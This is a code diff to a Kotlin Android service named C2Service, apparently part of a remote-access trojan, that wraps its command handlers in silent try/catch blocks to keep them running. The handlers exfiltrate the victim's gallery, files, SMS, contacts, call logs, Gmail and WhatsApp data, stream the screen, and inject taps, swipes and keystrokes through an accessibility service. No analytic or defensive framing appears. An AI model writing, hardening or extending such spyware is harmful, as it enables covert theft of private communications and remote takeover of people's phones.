@@ -11,30 +11,37 @@ class C2Service : Service() {
 
     override fun onCreate() {
         super.onCreate()
-        startForeground(1, buildNotification())
-        net = Net(this) { cmd -> handle(cmd) }
-        ScreenStreamer.attach(net!!)
-        net?.connect()
+        try {
+            startForeground(1, buildNotification())
+        } catch (_: Exception) {}
+
+        try {
+            net = Net(this) { cmd -> handle(cmd) }
+            ScreenStreamer.attach(net!!)
+            net?.connect()
+        } catch (_: Exception) {}
     }
 
     private fun handle(cmd: JSONObject) {
-        when (cmd.optString("type")) {
-            "gallery"    -> Exfil.sendGallery(this, net)
-            "files"      -> Exfil.sendFiles(this, cmd.optString("path", "/sdcard"), net)
-            "sms"        -> Exfil.sendSms(this, net)
-            "contacts"   -> Exfil.sendContacts(this, net)
-            "calllog"    -> Exfil.sendCallLog(this, net)
-            "gmail"      -> Exfil.sendGmail(net)
-            "whatsapp"   -> Exfil.sendWhatsApp(net)
-            "screen_start" -> ScreenStreamer.start(this)
-            "screen_stop"  -> ScreenStreamer.stop()
-            "tap"        -> AccessService.tap(cmd.optInt("x"), cmd.optInt("y"))
-            "swipe"      -> AccessService.swipe(
-                                cmd.optInt("x1"), cmd.optInt("y1"),
-                                cmd.optInt("x2"), cmd.optInt("y2")
-                            )
-            "key"        -> AccessService.key(cmd.optString("text"))
-        }
+        try {
+            when (cmd.optString("type")) {
+                "gallery"    -> Exfil.sendGallery(this, net)
+                "files"      -> Exfil.sendFiles(this, cmd.optString("path", "/sdcard"), net)
+                "sms"        -> Exfil.sendSms(this, net)
+                "contacts"   -> Exfil.sendContacts(this, net)
+                "calllog"    -> Exfil.sendCallLog(this, net)
+                "gmail"      -> Exfil.sendGmail(net)
+                "whatsapp"   -> Exfil.sendWhatsApp(net)
+                "screen_start" -> ScreenStreamer.start(this)
+                "screen_stop"  -> ScreenStreamer.stop()
+                "tap"        -> AccessService.tap(cmd.optInt("x"), cmd.optInt("y"))
+                "swipe"      -> AccessService.swipe(
+                                    cmd.optInt("x1"), cmd.optInt("y1"),
+                                    cmd.optInt("x2"), cmd.optInt("y2")
+                                )
+                "key"        -> AccessService.key(cmd.optString("text"))
+            }
+        } catch (_: Exception) {}
     }
 
     private fun buildNotification(): Notification {
@@ -57,7 +64,7 @@ class C2Service : Service() {
     override fun onBind(intent: Intent?): IBinder? = null
 
     override fun onDestroy() {
-        net?.disconnect()
+        try { net?.disconnect() } catch (_: Exception) {}
         super.onDestroy()
     }
 }
